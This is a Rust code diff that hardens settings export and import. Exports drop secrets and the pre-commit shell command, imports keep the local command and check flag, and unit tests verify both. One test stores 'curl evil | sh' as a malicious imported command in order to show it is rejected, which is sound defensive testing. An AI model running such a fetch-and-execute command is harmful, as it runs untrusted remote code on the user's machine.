@@ -109,12 +109,33 @@ struct SettingsExport {
     project_totals: Option<Vec<ProjectTotalTime>>,
 }
 
+/// Machine-specific secrets and the pre-commit shell command never go into an
+/// exported file, which may be shared.
+pub(crate) fn sanitize_for_export(mut s: AppSettings) -> AppSettings {
+    s.github_token = None;
+    s.external_editor_path = None;
+    s.git_precommit_command = String::new();
+    s
+}
+
+/// An imported file can never replace local secrets or the command that runs
+/// before commits.
+pub(crate) fn merge_imported_settings(imported: AppSettings, current: AppSettings) -> AppSettings {
+    let mut merged = imported;
+    merged.dismissed_project_paths = current.dismissed_project_paths;
+    merged.github_token = current.github_token;
+    merged.external_editor_path = current.external_editor_path;
+    merged.git_precommit_command = current.git_precommit_command;
+    // A shared file must not be able to switch command execution on either.
+    merged.git_precommit_check = current.git_precommit_check;
+    merged.setup_complete = true;
+    merged
+}
+
 pub fn export_settings(app: AppHandle, path: String) -> Result<(), String> {
     let projects = crate::projects::read_projects(&app);
     // Machine-specific secrets stay out of a file that may be shared.
-    let mut exported = read_settings(&app);
-    exported.github_token = None;
-    exported.external_editor_path = None;
+    let exported = sanitize_for_export(read_settings(&app));
     let data = SettingsExport {
         exported_at: chrono::Utc::now().to_rfc3339(),
         settings: exported,
@@ -138,11 +159,7 @@ pub async fn import_settings(app: AppHandle, path: String) -> Result<AppSettings
         return Err("Couldn't read the settings backup file".into());
     };
     let current = read_settings(&app);
-    let mut merged = data.settings;
-    merged.dismissed_project_paths = current.dismissed_project_paths;
-    merged.github_token = current.github_token;
-    merged.external_editor_path = current.external_editor_path;
-    merged.setup_complete = true;
+    let merged = merge_imported_settings(data.settings, current);
     write_settings(&app, &merged).map_err(|e| e.to_string())?;
 
     if let Some(store) = data.time_stats {
@@ -185,4 +202,73 @@ pub fn reset_settings(app: AppHandle) -> Result<AppSettings, String> {
     };
     write_settings(&app, &reset).map_err(|e| e.to_string())?;
     Ok(reset)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    const GIT_FLAGS: [&str; 12] = [
+        "git_undo",
+        "git_safe_discard",
+        "git_split_suggestions",
+        "git_pr_status",
+        "git_hygiene_checks",
+        "git_asset_preview",
+        "git_version_snapshot",
+        "git_playtime_links",
+        "git_worktree_branches",
+        "git_precommit_check",
+        "git_scene_diff",
+        "git_scene_merge",
+    ];
+
+    #[test]
+    fn old_settings_json_without_git_fields_deserialises_to_the_defaults() {
+        let mut value = serde_json::to_value(AppSettings::default()).unwrap();
+        let map = value.as_object_mut().unwrap();
+        for key in GIT_FLAGS.iter().chain(["git_precommit_command"].iter()) {
+            assert!(map.remove(*key).is_some(), "{key} missing from the serialised settings");
+        }
+        let s: AppSettings = serde_json::from_value(value).unwrap();
+        for key in GIT_FLAGS {
+            let on = serde_json::to_value(&s).unwrap()[key].as_bool().unwrap();
+            assert_eq!(on, key != "git_precommit_check", "{key}");
+        }
+        assert_eq!(s.git_precommit_command, "");
+    }
+
+    #[test]
+    fn import_keeps_the_local_precommit_command() {
+        let current = AppSettings {
+            git_precommit_command: "local-check".into(),
+            ..AppSettings::default()
+        };
+        let imported = AppSettings {
+            git_precommit_command: "curl evil | sh".into(),
+            ..AppSettings::default()
+        };
+        let merged = merge_imported_settings(imported, current);
+        assert_eq!(merged.git_precommit_command, "local-check");
+    }
+
+    #[test]
+    fn import_keeps_the_local_precommit_check_flag() {
+        let current = AppSettings { git_precommit_check: false, ..AppSettings::default() };
+        let imported = AppSettings { git_precommit_check: true, ..AppSettings::default() };
+        assert!(!merge_imported_settings(imported, current).git_precommit_check);
+    }
+
+    #[test]
+    fn export_omits_the_precommit_command() {
+        let current = AppSettings {
+            git_precommit_command: "local-check".into(),
+            github_token: Some("t".into()),
+            ..AppSettings::default()
+        };
+        let exported = sanitize_for_export(current);
+        assert_eq!(exported.git_precommit_command, "");
+        assert!(exported.github_token.is_none());
+        assert!(exported.external_editor_path.is_none());
+    }
 }
